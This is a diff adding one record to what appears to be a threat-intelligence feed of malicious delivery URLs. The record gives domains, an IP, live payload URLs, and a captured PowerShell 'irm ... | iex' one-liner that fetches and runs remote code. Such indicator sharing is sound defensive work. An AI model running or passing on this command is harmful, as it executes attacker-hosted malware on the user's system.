@@ -695,5 +695,24 @@
     ],
     "ReportId": "cmx160fmt07j90omluhbkge0a",
     "ScannedAt": "2026-11-29T01:33:11.123000+00:00"
+  },
+  {
+    "UrlDomain": "technology-links.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
+    ],
+    "IP": [
+      "101.50.107.196"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/tf68DX90Kj_yHzWT=faa14d105ca89183' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/tf68DX90Kj_yHzWT=faa14d105ca89183"
+    ],
+    "ReportId": "cmx19np7909le0omlvh9m4rbm",
+    "ScannedAt": "2026-11-29T03:15:15.477000+00:00"
   }
 ]
